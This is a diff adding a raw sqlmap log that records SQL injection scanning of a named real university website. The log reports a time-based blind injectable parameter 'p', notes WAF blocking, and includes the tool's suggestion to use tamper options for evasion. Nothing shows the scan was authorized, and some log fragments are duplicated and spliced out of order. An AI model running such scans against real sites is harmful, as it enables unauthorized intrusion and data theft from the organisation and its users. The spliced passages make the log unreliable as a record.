@@ -1,0 +1,72 @@
+https://teknik.trunojoyo.ac.id/?p=6047
+
+[18:50:06] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (BIGINT UNSIGNED)'
+[18:51:08] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXP)'
+[18:52:10] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (EXP)'
+[18:53:06] [INFO] testing 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)'
+[18:54:05] [INFO] testing 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)'
+[18:55:05] [INFO] testing 'MySQL >= 5.7.8 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON_KEYS)'
+[18:56:02] [WARNING] there is a possibility that the target (or WAF/IPS) is dropping 'suspicious' requests
+
+[19:49:29] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[19:50:11] [INFO] GET parameter 'p' appears to be 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' injectable 
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[19:50:11] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+
+[2/7] URL:
+GET https://teknik.trunojoyo.ac.id/events/?ical=1
+do you want to test this URL? [Y/n/q]
+> Y
+
+[21:53:23] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[21:53:44] [INFO] testing 'Generic UNION query (random number) - 1 to 10 columns'
+[21:54:08] [INFO] testing 'MySQL UNION query (NULL) - 1 to 10 columns'
+[21:54:45] [INFO] testing 'MySQL UNION query (random number) - 1 to 10 columns'
+[21:55:30] [WARNING] there is a possibility that the target (or WAF/IPS) is dropping 'suspicious' requests
+[21:55:30] [CRITICAL] connection timed out to the target URL. sqlmap is going to retry the request(s)
+[21:55:30] [WARNING] if the problem persists please try to lower the number of used threads (option '--threads')
+[21:56:03] [WARNING] GET parameter 'ical' does not seem to be injectable
+[21:56:03] [INFO] testing if parameter 'User-Agent' is dynamic
+[21:56:03] [WARNING] parameter 'User-Agent' does not appear to be dynamic
+[21:56:04] [WARNING] heuristic (basic) test shows that parameter 'User-Agent' might not be injectable
+[21:56:04] [INFO] testing for SQL injection on parameter 'User-Agent'
+[21:56:04] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+
+[00:19:51] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)'
+[00:20:05] [INFO] testing 'Oracle OR error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)'
+[00:20:17] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)'
+[00:20:30] [INFO] testing 'Oracle OR error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)'
+[00:20:44] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (DBMS_UTILITY.SQLID_TO_SQLHASH)'
+:29] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[19:50:11] [INFO] GET parameter 'p' appears to be 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' injectable 
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[19:50:11] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[00:20:58] [INFO] testing 'Oracle OR error-based - WHERE or HAVING clause (DBMS_UTILITY.SQLID_TO_SQLHASH)'
+[00:21:10] [INFO] testing 'Firebird AND error-based - WHERE or HAVING clause'
+[00:21:20] [INFO] testing 'Firebird OR error-based - WHERE or HAVING clause'
+
+[00:23:40] [INFO] testing 'ClickHouse inline queries'
+[00:23:41] [INFO] testing 'MySQL >= 5.0.12 stacked queries (comment)'
+[00:23:52] [INFO] parameter 'Host' appears to be 'MySQL >= 5.0.12 stacked queries (comment)' injectable 
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[00:23:52] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[00:23:52] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[00:23:52] [INFO] testing 'Generic UNION query (random number) - 1 to 20 columns'
+[00:23:53] [INFO] testing 'Generic UNION query (NULL) - 21 to 40 columns'
+[00:23:59] [INFO] testing 'Generic UNION query (random number) - 21 to 40 columns'
+[00:24:05] [INFO] testing 'Generic UNION query (NULL) - 41 to 60 columns'
+
+[00:24:22] [INFO] testing 'Generic UNION query (random number) - 61 to 80 columns'
+[00:24:29] [INFO] testing 'Generic UNION query (NULL) - 81 to 100 columns'
+[00:24:34] [INFO] testing 'Generic UNION query (random number) - 81 to 100 columns'
+[00:24:42] [INFO] checking if the injection point on Host parameter 'Host' is a false positive
+[00:24:42] [WARNING] false positive or unexploitable injection point detected
+[00:24:42] [WARNING] parameter 'Host' does not seem to be injectable
+[00:24:42] [ERROR] all tested parameters do not appear to be injectable. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment'), skipping to the next target
+
+[3/7] URL:
+GET https://teknik.trunojoyo.ac.id/wp-json/oembed/1.0/embed?url=https://teknik.trunojoyo.ac.id/event-calendar/
+do you want to test this URL? [Y/n/q]
+> Y
+
+
